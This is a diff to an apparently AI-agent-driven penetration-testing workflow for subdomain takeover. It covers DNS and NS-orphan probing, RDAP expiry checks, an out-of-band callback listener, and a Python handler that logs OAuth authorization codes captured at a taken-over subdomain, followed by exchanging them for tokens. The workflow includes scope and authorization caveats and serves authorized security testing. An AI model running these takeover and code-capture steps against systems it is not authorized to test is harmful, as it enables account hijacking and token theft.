@@ -38,7 +38,7 @@ This workflow uses only tools already present in the agent's runtime:
 - `execute_amass` for active brute / passive sweep when subfinder coverage is low.
 - `execute_httpx` for status / title / server / cert SAN / tech-detect probes across the resolved set.
 - `execute_nuclei` for the curated `takeovers/` template pack (140+ provider fingerprints).
-- `kali_shell` for `subzy` (90+ provider fingerprints, sharper than httpx -td banks), `dig`, `dnsx`, `dnsrecon`, `whois`, `host`, `nslookup`, `whatweb`, `curl`, `jq`, `interactsh-client` (verification listener), `ngrok` (expose your own claim from the sandbox), `python3 -m http.server` (serve PoC content).
+- `kali_shell` for `subzy` (90+ provider fingerprints, sharper than httpx -td banks), `dig`, `dnsx`, `dnsrecon`, `host`, `nslookup`, `whatweb`, `curl` (RDAP registration lookups via `https://rdap.org/domain/<name>`), `jq`, `interactsh-client` (verification listener - public, target-reachable OAST), `python3 -m http.server` (serve PoC content locally, or on your reverse port from the "Pre-Configured Payload Settings" block when a target must reach it - your tunnel is RedAmon-managed, do not start `ngrok`/`chisel` yourself).
 - `execute_code` for reading bulk JSON output, building CNAME chain graphs, looking up provider fingerprints, and orchestrating the claim/verify loop in one place.
 - `execute_curl` for raw HTTP/HTTPS probes against suspected dangling targets and for reading the resource at the alternate provider endpoint.
 
@@ -68,13 +68,13 @@ The goal of Phase 1 is to land in Phase 2 with a small, high-confidence list of 
    WHERE d.project_id = $project_id
    OPTIONAL MATCH (s)-[:HAS_DNS_RECORD]->(r:DNSRecord)
    OPTIONAL MATCH (s)-[:HAS_BASE_URL]->(b:BaseURL)
-   OPTIONAL MATCH (s)-[:HAS_CERTIFICATE]->(c:Certificate)
+   OPTIONAL MATCH (b)-[:HAS_CERTIFICATE]->(c:Certificate)
    RETURN s.name, s.ip, collect(DISTINCT r.type + ':' + r.value) AS records,
-          collect(DISTINCT b.url) AS urls, collect(DISTINCT c.subject_alt_names) AS sans
+          collect(DISTINCT b.url) AS urls, collect(DISTINCT c.san) AS sans
    ```
    If the graph already has `DNSRecord` nodes, jump directly to step 4. If it does not, run step 3 first.
 
-3. **Expand the subdomain inventory.** When the graph carries fewer than ~20 subdomains for the root domain, fan out passively first:
+3. **Expand the subdomain inventory.** `<root>` below is a scan root of an enumerated scope group (a `*.name` entry in the project's target list), which may sit below its registrable domain (`api.example.com` under `example.com`). A listed group's hosts are the whole scope: never enumerate under them. When the graph carries fewer than ~20 subdomains for that scan root, fan out passively first:
    ```
    execute_subfinder -d <root> -all -json -silent
    ```
@@ -132,9 +132,9 @@ The goal of Phase 1 is to land in Phase 2 with a small, high-confidence list of 
        if [ -z "$(dig +short A "$ns" AAAA "$ns")" ]; then
          echo "ORPHAN_NS host=$host ns=$ns"
        fi
-       # Check WHOIS expiry on the NS parent zone
+       # Check registration expiry on the NS parent zone (RDAP, no whois in image)
        parent=$(echo "$ns" | awk -F. '{print $(NF-1)"."$NF}')
-       expiry=$(whois "$parent" 2>/dev/null | grep -iE 'expir|expiry|paid-till' | head -1)
+       expiry=$(curl -s "https://rdap.org/domain/$parent" | jq -r '.events[]? | select(.eventAction=="expiration") | .eventDate' 2>/dev/null | head -1)
        echo "NS_PARENT host=$host ns=$ns parent=$parent $expiry"
      done
    done < /tmp/subs_all.txt | tee /tmp/ns_probe.txt
@@ -217,10 +217,10 @@ The goal of Phase 1 is to land in Phase 2 with a small, high-confidence list of 
 
    TLS clues are equally strong: a certificate whose CN/SAN belongs to the provider's default host (e.g. `*.amazonaws.com`, `*.azurewebsites.net`) instead of the subdomain itself usually means the provider is serving you a generic edge response, not the customer's resource.
 
-10. **Stand up the OOB verification listener** so Phase 2 verification can land instantly:
+10. **Stand up the OOB verification listener** so Phase 2 verification can land instantly: Replace `RUN` with a short random token you pick once for this workflow (for example the output of `openssl rand -hex 4`) and reuse it in every file name: all your chats share your sandbox's `/tmp`, so a fixed name would read another chat's callbacks as this one's.
    ```bash
-   interactsh-client -v -o /tmp/takeover-oast.log &
-   sleep 3 && grep -E "https?://[a-z0-9.-]+oast\." /tmp/takeover-oast.log | tail -1
+   interactsh-client -v -o /tmp/takeover-oast-RUN.log &
+   sleep 3 && grep -E "https?://[a-z0-9.-]+oast\." /tmp/takeover-oast-RUN.log | tail -1
    ```
    This callback URL is used in Phase 2 to confirm that DNS now resolves the taken-over subdomain to attacker-controlled infrastructure.
 
@@ -237,6 +237,8 @@ When the candidate list narrows to a small set of `(subdomain, provider, missing
 The goal of Phase 2 is one solid PoC for the report. Pick the highest-impact candidate from Phase 1 (NS delegation > storage / pages with full content control > CDN alt-domain > SaaS placeholder), claim the resource on the provider, and demonstrate that you control content / DNS / mail at the victim subdomain. Do not chase every candidate in parallel; one proven takeover per provider class is enough.
 
 Confirm the engagement scope explicitly authorizes "register and claim" on the third-party provider before going further. Some legal teams treat creating an S3 bucket named after the victim subdomain as an action that needs separate written approval.
+
+The provider CLIs in the claim steps below (`aws`, `gh`, `heroku`, `fastly`, `certbot`) are NOT in the Kali sandbox and need your own provider accounts and credentials: run them from the operator workstation, not through `kali_shell`. The agent should surface the exact resource name and claim steps for the operator to execute, then verify the result over HTTP with `execute_curl` / `curl`.
 
 #### 2.1 Storage and static-site hosting (S3, GCS, Azure Blob, GitHub/GitLab Pages, Netlify, Vercel)
 
@@ -319,9 +321,9 @@ If the CDN rejects the alias because it requires DNS-based proof of ownership, d
 
 Goal: control the nameservers responsible for an entire delegated zone, then publish arbitrary records.
 
-1. From Phase 1.6, identify a delegated subzone whose NS hostnames live under an expired parent. Confirm WHOIS expiry one more time:
+1. From Phase 1.6, identify a delegated subzone whose NS hostnames live under an expired parent. Confirm the registration expiry one more time (RDAP; the image has no whois):
    ```bash
-   whois <parent-of-ns>
+   curl -s "https://rdap.org/domain/<parent-of-ns>" | jq '.events'
    ```
 2. Register the parent (legal scope must permit purchasing domains on the engagement target's behalf or under a clearly-marked PoC company; if not, stop and report the orphan as a finding without claiming).
 3. Stand up authoritative NS for the parent (Route 53, Cloudflare, BIND on a sandbox VM); make the NS hostnames the same labels the victim NS records point at.
@@ -357,7 +359,16 @@ curl -sk "https://idp.target.tld/authorize?client_id=ABC&redirect_uri=https://vi
 ```
 If the IdP redirects without complaint, host a callback handler under the taken-over subdomain that logs the `code` parameter:
 ```python
-# execute_code (run on the sandbox; tunnel via ngrok if the bucket / Pages flow does not support custom logic)
+# execute_code. Prefer hosting the handler ON the taken-over infra (the claimed bucket /
+# Pages / storage endpoint) so the IdP's redirect reaches it directly. Only if that flow
+# cannot run custom logic, run it in the sandbox. Two DIFFERENT numbers from the
+# "Pre-Configured Payload Settings" block: the server LISTENS on your handler port
+# (LISTEN_PORT = the pool port, or 4444 when a tunnel is active, its ReverseListenerBindPort),
+# while the registered redirect_uri must resolve to the block's LHOST:LPORT (the public port
+# a tunnel forwards in; with ngrok the two differ). Your tunnel is RedAmon-managed - do NOT
+# start ngrok/chisel yourself, and never bind a sandbox service port (8000-8016, 4040).
+# This LISTEN_PORT is your reverse handler's: `ss -ltn` first. serve_forever holds it for ALL
+# your chats until execute_code's 120 s limit ends the script, so trigger the flow right away.
 import http.server, socketserver
 class H(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
@@ -365,7 +376,7 @@ class H(http.server.BaseHTTPRequestHandler):
             f.write(self.path + '\n')
         self.send_response(200); self.end_headers()
         self.wfile.write(b'ok')
-socketserver.TCPServer(('0.0.0.0', 8088), H).serve_forever()
+socketserver.TCPServer(('0.0.0.0', LISTEN_PORT), H).serve_forever()
 ```
 Trigger the flow as a user, fetch `/tmp/oauth_codes.log`, exchange the code for an access token, and stop. Do NOT enumerate the user's data once you hold a token; the report ships with a single redacted token and the redirect-uri configuration screenshot.
 
